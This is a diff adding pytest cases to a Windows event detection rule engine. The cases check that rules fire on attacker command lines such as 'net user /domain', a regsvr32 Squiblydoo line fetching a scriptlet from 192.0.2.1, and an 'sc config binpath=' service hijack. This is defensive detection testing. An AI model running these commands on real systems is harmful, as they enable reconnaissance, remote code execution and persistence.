@@ -1,4 +1,7 @@
+import time
+
 import pandas as pd
+import pytest
 from conftest import normal_events
 
 from primary.rule_engine import RuleEngine
@@ -51,6 +54,40 @@ def test_rule_engines_do_not_share_rules():
     first, second = RuleEngine(), RuleEngine()
     first.rules.clear()
     assert second.rules
+
+
+@pytest.mark.parametrize("command, fires", [
+    ("net user /domain", True), ("net.exe localgroup administrators", True), (r'"c:\windows\system32\net1.exe" user bob', True),
+    ("dotnet user-secrets list", False), ("telnet group", False),
+])
+def test_listing_accounts(command, fires):
+    fired = RuleEngine().evaluate({"event_id": 4688, "CommandLine": command})["fired_rules"]
+    assert [r["name"] for r in fired] == ["Net User/Group Enumeration"] * fires
+
+
+@pytest.mark.parametrize("program, command, name", [
+    ("regsvr32.exe", "regsvr32 /s /u /i:http://192.0.2.1/x.sct scrobj.dll", "Regsvr32 Squiblydoo"),
+    ("regsvr32.exe", "regsvr32 /s /n file.dll", "Regsvr32 Squiblydoo"), ("regsvr32.exe", "regsvr32 /u /s file.dll", None),
+    ("sc.exe", "sc config spooler binpath= c:\\x.exe", "Service Binary Path Modification"), ("sc.exe", "sc query binpath", None),
+])
+def test_order_of_arguments(program, command, name):
+    fired = RuleEngine().evaluate({"event_id": 4688, "CommandLine": command, "NewProcessName": program})["fired_rules"]
+    assert [r["name"] for r in fired] == [name] * (name is not None)
+
+
+@pytest.mark.parametrize("piece", ["/s", "rm ", "config ", "net ", "powershell -e", "process  ", "| "])
+def test_no_command_line_takes_long(engine, piece):
+    event = {"event_id": 4688, "CommandLine": piece * (200_000 // len(piece)), "NewProcessName": "regsvr32 sc.exe wmic certutil"}
+    started = time.perf_counter()
+    engine.process_event(event)
+    assert time.perf_counter() - started < 2
+
+
+def test_stored_alerts_can_be_asked_for_by_severity(engine):
+    engine.process_event(MIMIKATZ)
+    engine.process_event({"event_id": 5140, "timestamp": "2026-11-02T12:00:00Z", "SubjectUserName": "bob", "computer": "ws1"})
+    assert [a["severity"] for a in engine.alerts.load()] == ["CRITICAL", "MEDIUM"]
+    assert [a["severity"] for a in engine.alerts.load("HIGH")] == ["CRITICAL"]
 
 
 def test_daily_and_weekly_run(engine):
